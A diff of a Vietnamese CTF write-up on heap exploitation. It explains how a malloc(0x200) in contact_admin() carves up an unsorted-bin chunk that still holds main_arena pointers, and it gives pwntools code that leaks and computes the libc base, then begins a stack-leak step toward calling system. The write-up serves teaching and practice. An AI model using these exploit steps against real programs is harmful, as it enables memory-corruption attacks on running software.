@@ -219,32 +219,32 @@ Chunk mà ta thay đổi chunk size đã được đẩy vào unsorted bins. Lú
 
 <img width="997" height="505" alt="image6" src="https://github.com/user-attachments/assets/eea8ea47-de6c-4d13-9058-338ddbbc0c71" />
 
-Hàm `contact_admin()` có gọi `malloc(0x200)`, chương trình sẽ tìm trong các bins một chunk >= 0x210. Mà ta đã free chunk vào unsorted bins có sức chứa đủ đáp ứng.
-Chương trình sẽ cắt một phần chunk trong đó để cấp phát. 
+Hàm `contact_admin()` có gọi `malloc(0x200)`.
+
+`malloc()` sẽ tìm các chunk trong bins để lấy chunk có size đáp ứng được 0x200. Mà trong unsorted có sẵn chunk 0x701 lúc này sẽ bị cắt đi 0x200 đầu để cấp phát.
 
 Chunk được cấp phát xong vẫn giữ nguyên `main_arena` bên trong. Chỉ cần nhập 8 BYTE không NULL thì có thể chạy print với format `%s` leak địa chỉ đằng sau.
 
+- Script:
 
-
+Đăng nhập vào tài khoản bất kì rồi gọi `contact_admin()`:
 ```py
-for i in range(20):
-    p.sendlineafter(b'choice:',b'1')
-    p.sendafter(b'username:',f'{i}'.encode())
-    p.sendafter(b'password:',f'{i}'.encode())
-    p.sendafter(b'number:',f'{i}'.encode())
-    p.sendlineafter(b'balance:',f'{i}'.encode())
-    p.sendlineafter(b'(MB):',f'{i}'.encode())
-    p.sendlineafter(b'minutes:',f'{i}'.encode())
+p.sendlineafter(b'choice:',b'2')
+p.sendafter(b'username:',b'a')
+p.sendafter(b'password:',b'a')
+p.sendlineafter(b'choice:',b'10')
+p.sendlineafter(b'you?',b'b'*8)
 
-2. Free 2 tài khoản để lúc sau thực hiện fake chunk.
-
-```py
-for i in range(2):
-    p.sendlineafter(b'choice:',b'2')
-    p.sendafter(b'username',f'{i}'.encode())
-    p.sendafter(b'password',f'{i}'.encode())
-    p.sendlineafter(b'choice:',b'8')
+p.recvuntil(b'b'*8)
+libc_leak=u64(p.recv(6)+b'\x00\x00')
+libc.address=libc_leak-0x21b10a
+p.sendlineafter(b'history?',b'0')
+log.info('libc.address:'+hex(libc.address))
 ```
+Lúc này đã có được địa chỉ libc:
 
+<img width="950" height="701" alt="image" src="https://github.com/user-attachments/assets/bc5fa8dc-c083-4894-90ea-cff4c429afee" />
 
+## Stack leak
+Khi đã có libc base thì có thể gọi system nhưng trước tiên cần có nơi để ghi đè chuyển hướng.
 
